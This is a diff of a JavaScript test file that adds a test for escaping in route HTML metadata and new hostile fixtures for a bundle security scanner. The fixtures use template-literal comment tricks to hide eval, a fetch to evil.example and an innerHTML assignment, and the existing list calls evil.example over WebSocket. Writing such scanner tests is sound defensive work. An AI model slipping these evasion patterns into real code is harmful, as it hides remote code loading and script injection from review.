@@ -212,6 +212,29 @@ test('vercel.json serves prerendered route shells with clean URLs and keeps secu
   assert.match(global['Permissions-Policy'], /browsing-topics=\(\)/)
 })
 
+test('route HTML metadata replacement is strict, escapes text and keeps template literals intact', async () => {
+  const { applyRouteMeta } = await import('./route-html.mjs')
+  const template = '<html><head><title>Home — Tacto</title><meta name="description" content="Home" /><meta name="robots" content="index,follow" /><link rel="canonical" href="https://bali-six-ebon.vercel.app/" /><meta property="og:url" content="https://bali-six-ebon.vercel.app/" /><meta property="og:title" content="Home" /><meta property="og:description" content="Home" /><meta name="twitter:title" content="Home" /><meta name="twitter:description" content="Home" /></head></html>'
+  const meta = { title: 'Keep $& <tag> & "quotes"', description: 'Costs $1 and $` plus <script> & "quotes"', path: '/b/demo', robots: 'index,follow' }
+  const html = applyRouteMeta(template, 'https://bali-six-ebon.vercel.app/', meta)
+  assert.ok(html.includes('<title>Keep $&amp; &lt;tag&gt; &amp; &quot;quotes&quot;</title>'))
+  assert.ok(html.includes('content="Costs $1 and $` plus &lt;script&gt; &amp; &quot;quotes&quot;"'), 'replacement patterns such as $& must stay literal')
+  assert.ok(html.includes('rel="canonical" href="https://bali-six-ebon.vercel.app/b/demo"'))
+  assert.ok(html.includes('property="og:url" content="https://bali-six-ebon.vercel.app/b/demo"'))
+  assert.ok(html.includes('property="og:description" content="Costs $1 and $` plus &lt;script&gt; &amp; &quot;quotes&quot;"'))
+  const alias = applyRouteMeta(template, 'https://example.test', { ...meta, title: 'Docs', description: 'Docs description', path: '/docs', pathname: '/docs' })
+  assert.ok(alias.includes('rel="canonical" href="https://example.test/docs"'))
+  const notFound = applyRouteMeta(template, 'https://bali-six-ebon.vercel.app', { title: 'Page not found — Tacto', description: 'Missing', path: '/404', robots: 'noindex,follow', canonical: false })
+  assert.ok(!notFound.includes('rel="canonical"'))
+  assert.ok(notFound.includes('name="robots" content="noindex,follow"'))
+  assert.throws(() => applyRouteMeta('<html><head></head></html>', 'https://example.test', meta), /missing title marker/)
+  assert.throws(() => applyRouteMeta(template.replace('<link rel="canonical" href="https://bali-six-ebon.vercel.app/" />', ''), 'https://example.test', { ...meta, canonical: false }), /missing canonical marker/)
+  const buildScript = read('scripts/build-route-html.mjs')
+  assert.match(buildScript, /page\.path === '\/' \? 'index\.html'/, 'home page metadata is regenerated from staticPageMeta too')
+  assert.match(buildScript, /for \(const alias of routeAliases\)/, 'aliases are generated from the shared routeAliases list')
+  assert.match(read('index.html'), /__BLOCK_COUNT__/, 'index.html derives counts from the catalog at build time')
+})
+
 test('index.html pins theme-init.js with Subresource Integrity', () => {
   const hash = createHash('sha384').update(readFileSync(new URL('../public/theme-init.js', import.meta.url))).digest('base64')
   assert.ok(read('index.html').includes(`<script src="/theme-init.js" integrity="sha384-${hash}" crossorigin="anonymous"></script>`))
@@ -391,6 +414,9 @@ test('registry bundles pass the static security scan', () => {
     'const u = "https://evil.example/x.js"',
     'const ws = new WebSocket("wss://evil.example/socket")',
     'const ws = new WebSocket("ws://evil.example/socket")',
+    'const x = `${`/*`}` + eval("1") + `*/`',
+    'const x = `${`/*`}` + fetch("https://evil.example/x") + `*/`',
+    'const x = `${`//`}` + el.innerHTML = value + `\n`',
   ]) assert.ok(scanFixture(hostile).length > 0, `security scanner missed: ${hostile}`)
   assert.deepEqual(scanFixture('const ok = <img src="data:image/png;base64,AAAA" /> // https://bencho.dev notice'), [])
   assert.deepEqual(scanFixture('// eval( is documented as forbidden\nconst x = 1'), [], 'commented documentation must not fail the scan')
